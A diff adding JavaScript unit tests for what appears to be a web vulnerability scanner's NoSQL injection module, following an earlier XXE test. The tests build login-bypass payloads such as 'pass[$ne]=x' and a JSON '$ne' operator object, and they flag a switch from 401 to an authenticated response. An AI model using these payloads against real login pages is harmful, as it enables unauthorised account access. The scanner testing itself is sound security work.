@@ -520,3 +520,23 @@ test("XXE: the resolved file contents (or the lab flag) are a hit; a normal resu
   assert.ok(xxeFinding("just lab-flag{xxe-blind} here").dangerous);
   assert.equal(xxeFinding("<result>ok</result>").dangerous, false);
 });
+
+import { NOSQL_OPS, nosqlInject, nosqlFinding } from "./lib.js";
+
+test("NoSQL: a parameter becomes a bracket-key operator (form/query) or an operator object (JSON)", () => {
+  const form = { url: "http://h/login", method: "POST", headers: [{ name: "Content-Type", value: "application/x-www-form-urlencoded" }], body: "user=admin&pass=secret" };
+  assert.equal(nosqlInject(form, { where: "body", name: "pass" }, "$ne", "x").body, "user=admin&pass[$ne]=x");
+  const q = { url: "http://h/login?user=admin&pass=secret", method: "GET", headers: [], body: "" };
+  assert.equal(nosqlInject(q, { where: "query", name: "pass" }, "$ne", "x").url, "http://h/login?user=admin&pass[$ne]=x");
+  const json = { url: "http://h/login", method: "POST", headers: [{ name: "Content-Type", value: "application/json" }], body: '{"user":"admin","pass":"secret"}' };
+  assert.deepEqual(JSON.parse(nosqlInject(json, { where: "body", name: "pass" }, "$ne", "").body), { user: "admin", pass: { $ne: "" } });
+  assert.ok(NOSQL_OPS.some((o) => o.op === "$ne") && NOSQL_OPS.some((o) => o.op === "$regex"));
+});
+
+test("NoSQL: a flip from a failing baseline to an authenticated response is the tell", () => {
+  const base = { status: 401, body: '{"ok":false}' };
+  assert.ok(nosqlFinding(base, { status: 200, body: '{"authed_as":"admin","flag":"lab-flag{nosqli}"}' }).dangerous);
+  assert.ok(nosqlFinding(base, { status: 200, body: '{"authed_as":"admin"}' }).dangerous);
+  assert.ok(nosqlFinding(base, { status: 200, body: "lab-flag{nosqli}" }).flag);
+  assert.equal(nosqlFinding(base, { status: 401, body: '{"ok":false}' }).dangerous, false);
+});
